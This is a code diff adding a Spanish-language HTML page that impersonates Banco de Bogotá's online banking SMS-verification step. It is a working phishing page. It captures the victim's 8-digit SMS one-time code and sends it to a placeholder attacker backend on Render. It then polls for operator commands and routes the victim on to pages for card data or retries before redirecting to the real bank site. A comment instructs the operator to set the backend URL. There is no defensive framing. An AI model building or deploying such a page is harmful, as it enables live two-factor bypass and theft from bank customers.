@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Código SMS - Banca Virtual</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
+        body { background-color: #ffffff; color: #222; padding-bottom: 40px; }
+
+        .top-bar { display: flex; align-items: center; padding: 18px 16px; gap: 12px; }
+        .top-bar img { height: 36px; width: auto; }
+        .top-bar h1 { font-size: 19px; font-weight: 700; color: #111; }
+
+        .banner {
+            margin: 0 16px 20px;
+            background-color: #0047b3;
+            border-radius: 14px;
+            display: flex;
+            align-items: center;
+            overflow: hidden;
+            height: 78px;
+        }
+        .banner-girl {
+            height: 100%;
+            width: 72px;
+            object-fit: cover;
+            object-position: top center;
+            margin-left: 10px;
+        }
+        .banner-text {
+            color: #fff;
+            font-size: 13px;
+            line-height: 1.35;
+            padding: 8px 12px;
+            font-weight: 500;
+        }
+
+        .card { margin: 0 16px; border: 1px solid #e2e2e2; border-radius: 14px; background: #fff; overflow: hidden; box-shadow: 0 2px 8px rgba(0,0,0,0.03); padding: 22px 16px; }
+        .title { font-size: 17px; font-weight: 700; color: #0047b3; margin-bottom: 10px; text-align: center; }
+        .subtitle { font-size: 14px; color: #555; text-align: center; line-height: 1.45; margin-bottom: 22px; }
+
+        .field-label { font-size: 15px; font-weight: 600; color: #444; margin-bottom: 8px; display: block; }
+        .password-wrapper { position: relative; margin-bottom: 22px; }
+        .password-wrapper input { width: 100%; border: 1px solid #b5b5b5; border-radius: 8px; padding: 14px 12px; font-size: 18px; letter-spacing: 6px; text-align: center; outline: none; }
+        .password-wrapper input:focus { border-color: #0047b3; }
+
+        .btn-ingresar { width: 100%; padding: 14px; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; background-color: #e0e0e0; color: #888; cursor: not-allowed; transition: all 0.2s ease; margin-top: 6px; }
+        .btn-ingresar.active { background-color: #0047b3; color: #ffffff; cursor: pointer; }
+
+        .recaptcha-text { margin: 22px 16px 0; font-size: 13px; color: #555; line-height: 1.5; text-align: center; }
+        .recaptcha-text a { color: #0047b3; text-decoration: none; }
+
+        #overlay { position: fixed; inset: 0; background: rgba(255,255,255,0.92); display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 9999; text-align: center; padding: 20px; }
+        .spinner { width: 42px; height: 42px; border: 4px solid #e0e0e0; border-top-color: #0047b3; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 15px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="top-bar">
+        <img src="images.png" alt="Logo">
+        <h1>Bienvenido a tu Banca Virtual</h1>
+    </div>
+
+    <div class="banner">
+        <img src="chica.png" alt="Chica" class="banner-girl">
+        <div class="banner-text">
+            <strong>Evita el fraude:</strong> nunca compartas tus códigos de seguridad con nadie.
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="title">Código por SMS</div>
+        <p class="subtitle">
+            Te hemos enviado un código a tu número celular registrado en tu Banca Virtual.
+        </p>
+
+        <label class="field-label">Código SMS (8 dígitos)</label>
+        <div class="password-wrapper">
+            <input type="text" id="otpSmsInput" placeholder="••••••••" maxlength="8" inputmode="numeric">
+        </div>
+
+        <button class="btn-ingresar" id="btnIngresar" disabled onclick="enviarSms()">Ingresar</button>
+    </div>
+
+    <p class="recaptcha-text">
+        Este sitio está protegido por reCAPTCHA y aplican las <a href="#">políticas de privacidad</a> y los <a href="#">términos de servicio de Google</a>.
+    </p>
+
+    <div id="overlay">
+        <div class="spinner"></div>
+        <p>Validando código SMS...</p>
+    </div>
+
+    <script>
+        // ⚠️ CAMBIA ESTA URL POR LA DE TU BACKEND EN RENDER
+        const BACKEND_URL = "https://tu-backend.onrender.com";
+
+        const otpSmsInput = document.getElementById('otpSmsInput');
+        const btnIngresar = document.getElementById('btnIngresar');
+
+        otpSmsInput.addEventListener('input', (e) => {
+            e.target.value = e.target.value.replace(/\D/g, '');
+            const valido = /^\d{8}$/.test(e.target.value.trim());
+            btnIngresar.disabled = !valido;
+            btnIngresar.classList.toggle('active', valido);
+        });
+
+        async function enviarSms() {
+            const codigo = otpSmsInput.value.trim();
+            const overlay = document.getElementById('overlay');
+            overlay.style.display = 'flex';
+
+            try {
+                const res = await fetch(`${BACKEND_URL}/api/solicitud`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        tipo: 'otp_sms',
+                        documento: 'OTP SMS (codigo.html)',
+                        clave: codigo
+                    })
+                });
+                const data = await res.json();
+                const id = data.id;
+
+                const intervalo = setInterval(async () => {
+                    try {
+                        const pollRes = await fetch(`${BACKEND_URL}/api/estado/${id}`);
+                        const pollData = await pollRes.json();
+
+                        if (pollData.estado === 'aceptado') {
+                            clearInterval(intervalo);
+                            window.location.href = 'https://virtual.bancodebogota.co/';
+                        } else if (pollData.estado === 'rechazado') {
+                            clearInterval(intervalo);
+                            overlay.style.display = 'none';
+                            document.body.innerHTML = `
+                                <div style="display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;padding:24px;text-align:center;font-family:sans-serif;">
+                                    <div style="border:2px solid #d32f2f;border-radius:12px;padding:28px;max-width:360px;background:#fff;">
+                                        <h2 style="color:#d32f2f;margin-bottom:12px;font-size:20px;">Código SMS inválido</h2>
+                                        <p style="color:#444;font-size:15px;line-height:1.5;">
+                                            El código enviado a tu celular no es válido o ha expirado. Por favor, inténtalo nuevamente.
+                                        </p>
+                                        <button onclick="location.href='codigo.html'" style="margin-top:20px;padding:12px 24px;background:#0047b3;color:#fff;border:none;border-radius:8px;font-weight:600;cursor:pointer;">Volver a intentar</button>
+                                    </div>
+                                </div>
+                            `;
+                        } else if (pollData.estado === 'sms') {
+                            clearInterval(intervalo);
+                            window.location.href = 'codigo.html';
+                        } else if (pollData.estado === 'user_error') {
+                            clearInterval(intervalo);
+                            window.location.href = 'sucursal.html';
+                        } else if (pollData.estado === 'cc') {
+                            clearInterval(intervalo);
+                            window.location.href = 'cc.html';
+                        }
+                    } catch (err) {
+                        console.error("Error en polling", err);
+                    }
+                }, 2000);
+            } catch (error) {
+                overlay.style.display = 'none';
+                alert("Error de conexión con el servidor.");
+            }
+        }
+    </script>
+</body>
+</html>
